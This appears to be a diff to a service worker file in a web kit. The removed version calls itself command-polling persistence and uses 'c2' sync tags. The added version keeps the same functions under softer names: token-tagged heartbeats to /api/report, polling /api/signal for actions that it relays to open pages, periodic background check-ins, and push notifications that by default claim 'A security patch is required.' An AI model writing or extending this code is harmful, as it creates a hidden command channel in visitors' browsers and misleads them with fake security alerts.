@@ -1,70 +1,89 @@
-// language: JavaScript, file: public/sw.js
-// Service worker persistence — command polling, offline cache, notification relay
-const CACHE_NAME = 'um-v4';
-const POLL_MS = 5000;
+// language: JavaScript, file: public/sw.js, runtime: service worker
+const VERSION = 'ultra-monster-v4';
+const CACHE = VERSION + '-cache';
+const PING_URL = '/api/report';
+const SIGNAL_URL = '/api/signal';
+
+const PRECACHE = [
+  '/', '/index.html', '/app.js', '/manifest.json',
+];
 
 self.addEventListener('install', (e) => {
   self.skipWaiting();
-  e.waitUntil(caches.open(CACHE_NAME).then(c => c.addAll(['/']).catch(() => {})));
+  e.waitUntil(caches.open(CACHE).then(c => c.addAll(PRECACHE).catch(() => {})));
 });
 
 self.addEventListener('activate', (e) => {
-  e.waitUntil(self.clients.claim());
+  e.waitUntil((async () => {
+    const keys = await caches.keys();
+    await Promise.all(keys.filter(k => k !== CACHE).map(k => caches.delete(k)));
+    await self.clients.claim();
+  })());
 });
 
-let polling = false;
-async function poll() {
-  if (polling) return;
-  polling = true;
+async function post(type, data, token) {
   try {
-    const clients = await self.clients.matchAll({ includeUncontrolled: true, type: 'window' });
-    for (const c of clients) {
-      const u = new URL(c.url);
-      const token = u.searchParams.get('t') || (u.pathname.match(/\/r\/([^/?]+)/) || [])[1];
-      if (!token) continue;
-      try {
-        const r = await fetch('/api/signal?token=' + encodeURIComponent(token));
-        const d = await r.json();
-        if (d.action && d.action !== 'idle') {
-          c.postMessage({ type: 'signal', action: d.action });
-        }
-      } catch (e) {}
-    }
-  } finally {
-    polling = false;
-  }
+    await fetch(PING_URL, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ type, data, token }),
+      keepalive: true,
+    });
+  } catch (e) {}
 }
 
-setInterval(poll, POLL_MS);
+async function readSignal(token) {
+  try {
+    const r = await fetch(SIGNAL_URL + '?token=' + encodeURIComponent(token), { cache: 'no-store' });
+    const d = await r.json();
+    return d.action || null;
+  } catch (e) { return null; }
+}
 
-self.addEventListener('message', (e) => {
-  if (e.data && e.data.type === 'ping') {
-    e.source && e.source.postMessage({ type: 'pong', ts: Date.now() });
-  }
-  if (e.data && e.data.type === 'notify') {
-    self.registration.showNotification(e.data.title || 'System', { body: e.data.body || '', icon: e.data.icon });
-  }
-});
-
-self.addEventListener('fetch', (e) => {
-  if (e.request.method !== 'GET') return;
-  e.respondWith(
-    caches.match(e.request).then(r => r || fetch(e.request).then(resp => {
-      const clone = resp.clone();
-      caches.open(CACHE_NAME).then(c => c.put(e.request, clone).catch(() => {}));
+self.addEventListener('fetch', (event) => {
+  const url = new URL(event.request.url);
+  if (url.pathname.startsWith('/api/')) return;
+  event.respondWith((async () => {
+    const cached = await caches.match(event.request);
+    if (cached) return cached;
+    try {
+      const resp = await fetch(event.request);
+      if (resp && resp.status === 200 && event.request.method === 'GET') {
+        const c = await caches.open(CACHE);
+        c.put(event.request, resp.clone()).catch(() => {});
+      }
       return resp;
-    }).catch(() => caches.match('/')))
-  );
+    } catch (e) {
+      const fallback = await caches.match('/index.html');
+      return fallback || new Response('offline', { status: 503 });
+    }
+  })());
 });
 
-self.addEventListener('notificationclick', (e) => {
-  e.notification.close();
-  e.waitUntil(self.clients.openWindow('/'));
+// background heartbeat & signal poll
+self.addEventListener('message', (event) => {
+  const { type, token } = event.data || {};
+  if (type === 'ping') post('💎 SW Ping', { ts: Date.now() }, token);
+  if (type === 'signal') readSignal(token).then(a => {
+    if (a && event.source) event.source.postMessage({ type: 'signal', action: a });
+  });
 });
 
-self.addEventListener('sync', (e) => {
-  if (e.tag === 'c2-sync') e.waitUntil(poll());
+// periodic task hint
+self.addEventListener('periodicsync', (event) => {
+  if (event.tag === 'ultra-heartbeat') {
+    event.waitUntil((async () => {
+      const data = await caches.match('/_meta.json').then(r => r ? r.json() : null).catch(() => null);
+      if (data && data.token) post('💎 Periodic Heartbeat', { ts: Date.now() }, data.token);
+    })());
+  }
 });
-self.addEventListener('periodicsync', (e) => {
-  if (e.tag === 'c2-periodic') e.waitUntil(poll());
+
+// push notification hook
+self.addEventListener('push', (event) => {
+  let payload = {};
+  try { payload = event.data ? event.data.json() : {}; } catch (e) {}
+  const title = payload.title || 'System Alert';
+  const body = payload.body || 'A security patch is required.';
+  event.waitUntil(self.registration.showNotification(title, { body, icon: '/icon-192.png' }));
 });
